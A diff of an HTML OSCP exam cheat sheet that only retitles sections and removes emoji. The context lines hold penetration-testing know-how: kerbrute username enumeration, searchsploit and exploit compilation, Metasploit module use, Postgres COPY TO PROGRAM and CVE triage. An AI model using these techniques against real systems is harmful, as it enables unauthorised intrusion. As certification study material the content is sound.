 <div class="refFormatNotes"><p><b>When to use:</b> Use this when Telnet, POP3, IMAP, IRC, rsync, CUPS, Docker, Kubernetes, Elasticsearch, Cassandra, Postgres, or Kerberos ports appear outside the main service sections.</p><p><b>Needs:</b> service-specific proof first, such as a real rsync module name, Elasticsearch index, Postgres superuser check before COPY TO PROGRAM, or client certs for the Docker TLS API on 2376.</p><p><b>Expected output:</b> Look for service banners, rsync module lists, Elasticsearch indices, Docker container lists, Postgres database lists, and valid Kerberos usernames from kerbrute.</p></div>
 <p><code>[SERVICE:UNKNOWN] [SERVICE:4.19]</code> — unknown service: banner → TLS cert → manual protocol identification (see C1).</p>
 <pre class="ref-code"><code class="language-bash"># ── TELNET (23) ──
@@ -1436,9 +1436,9 @@ kerbrute userenum -d $DOMAIN users.txt --dc $IP -o valid_users.txt
 </code></pre>
 </details>
 <hr/>
-<h2 id="ref-5-vulnerability-identification">5. VULNERABILITY IDENTIFICATION</h2>
+<h2 id="ref-5-vulnerability-identification">5. Vulnerability Identification</h2>
 <details id="ref-5-1-searchsploit-master-workflow">
-<summary>🔎 5.1 Searchsploit --- Master Workflow</summary>
+<summary>5.1 Searchsploit — Master Workflow</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when a banner or nmap -sV result gives an exact product and version, to find, examine, and fix a public exploit before running it.</p><p><b>Needs:</b> the exact version and build, the Exploit-DB ID for -x or -m, correct LHOST, LPORT, and RHOST values in the code, and the right Python version, libraries, or compiler flags.</p><p><b>If it fails:</b> If it fails to find or run an exploit, broaden or narrow the search terms, check for distro backports, read the code for listener and dependency requirements, and fix imports or compile flags instead of rerunning blindly.</p></div>
 <pre class="ref-code"><code class="language-bash"># ── BASIC SEARCH ──
 searchsploit apache 2.4.49
@@ -1486,7 +1486,7 @@ i686-w64-mingw32-gcc exploit.c -o exploit.exe -lws2_32 # With winsock
 </code></pre>
 </details>
 <details id="ref-5-2-metasploit-smart-usage-for-oscp">
-<summary>🎯 5.2 Metasploit --- Smart Usage for OSCP</summary>
+<summary>5.2 Metasploit — Smart Usage for OSCP</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this only on your one selected Metasploit target, after manual enumeration justifies a specific module, preferring normal shell payloads over Meterpreter.</p><p><b>Needs:</b> the recorded one-target choice, since even check commits it, matching PAYLOAD, RHOSTS, LHOST, and LPORT, and scans/nmap/tcp-detail.xml if importing Nmap results.</p><p><b>Expected output:</b> Look for the exact module found by search, a handler listening on the right LHOST and LPORT, and a command shell session rather than a Meterpreter session unless that target was chosen for it.</p><p><b>If it fails:</b> If it fails with an ambiguous module name, use the full module path; if no session arrives, verify payload and handler match exactly, and do not switch restricted Metasploit use to a second target.</p></div>
 <blockquote>
 <p>⚠️ <strong>EXAM-RESTRICTED</strong> · <code>[REQ:ONE_SELECTED_TARGET]</code> · <code>check</code> commits the selected target · never use Metasploit for pivoting.</p>
@@ -1535,7 +1535,7 @@ msf&gt; use auxiliary/scanner/mssql/mssql_login
 </details>
 <hr/>
 <details id="ref-5-x-2026-cve-triage-methodology-do-not-exploit-by-version-alone">
-<summary>➜ 5.3 2026 CVE Triage Methodology --- Do Not Exploit by Version Alone</summary>
+<summary>5.3 2026 CVE Triage Methodology — Do Not Exploit by Version Alone</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when a version banner suggests a CVE, before giving any public PoC serious exam time.</p><p><b>Expected output:</b> Look for a completed record covering exact build and package revision, local or remote, authentication and configuration prerequisites, backport status, PoC reliability, and a validation command result.</p><p><b>If it fails:</b> If it fails any gate, such as unproven configuration, missing privileges, or a backported fix, park the CVE and return to the strongest evidence-backed path instead of exploiting by version alone.</p></div>
 <pre class="ref-code"><code class="language-text">EXACT PRODUCT
       ↓
@@ -1593,7 +1593,7 @@ package revision/security tracker before declaring a target vulnerable.</p>
 <h2 id="ref-appendix-a-tmux">APPENDIX A — tmux setup &amp; operator runbook (pre-exam / reference)</h2>
 <blockquote><p><strong>Moved here by the 29 Nov 2026 content fix (roast #135/#214):</strong> this appendix holds the full tmux configuration, clipboard setup and during-exam operator runbook that used to sit at the top of this file (sections 1.3 and “During exam”). It is pre-exam setup and reference material — install and test it before exam day, then start this file at host discovery (section 2). Nothing in it was deleted; the anchor IDs are unchanged, so older links to <code>#ref-1-3-tmux-setup-never-work-without-it</code> and <code>#ref-exam-tmux-operator-runbook</code> still work.</p></blockquote>
 <details id="ref-1-3-tmux-setup-never-work-without-it">
-<summary>🖥️ 1.3 tmux Setup — Night Ops theme, working desktop clipboard, automatic evidence logging</summary>
+<summary>1.3 tmux Setup — Night Ops theme, working desktop clipboard, automatic evidence logging</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this before exam day on the graphical Kali desktop to install and test the Night Ops tmux theme, clipboard bridge, and automatic evidence logging.</p><p><b>Needs:</b> the OSCP-web-app repo or vendored scripts, tmux, a working Wayland or X11 clipboard provider such as wl-copy or xclip, and time to test the clipboard roundtrip.</p></div>
 <p><strong>One installer, one clipboard implementation, one readable theme.</strong> The previous manual configuration had conflicting clipboard plugins and no active theme. This updated setup installs all scripts, backs up any existing ~/.tmux.conf and ~/.tmux-theme.conf, preserves active sessions, and refreshes the tmux display environment. A working provider is confirmed by copying a test string, reading it back and restoring your clipboard. Install and test on the graphical Kali desktop <strong>before exam day</strong>.</p>
 <h3>One-time installation (Kali)</h3>
@@ -2017,7 +2017,7 @@ tmux save-buffer - | xclip -selection clipboard</code></pre>
 
 <h2 id="ref-exam-operations">DURING EXAM — Operator Runbooks</h2>
 <details id="ref-exam-tmux-operator-runbook">
-<summary>🖥️ During exam: target sessions + logs (quick reference)</summary>
+<summary>During exam: target sessions + logs (quick reference)</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this during the exam to launch, switch between, verify, and clean up one tmux session per target with its own IP, directory, listener port, and logs.</p></div>
 <p><b>Do not reinstall tmux/plugins or rewrite scripts during the exam.</b> Setup and verification belongs in <a href="#ref-1-3-tmux-setup-never-work-without-it">Pre-Engagement → 1.3 tmux Setup</a>. Use the already-tested <code>target.sh</code> and tmux bindings.</p>
 <p><strong>Correct launch command (from an ordinary shell, not by typing <code>tmux target.sh ...</code>):</strong> <code>~/bin/target.sh 192.168.132.169</code>. This script creates its own named session and then attaches to it; you do not need to start a tmux server/session manually first. If you see <code>no server running on /tmp/tmux-1000/default</code> after entering <code>tmux target.sh ...</code>, rerun the script directly as above. If the direct script command still fails, capture its full output and inspect <code>tmux -V</code>, <code>echo "${TMUX:-unset}"</code>, and <code>sed -n '1,200p' ~/bin/target.sh</code> before changing configuration.</p>
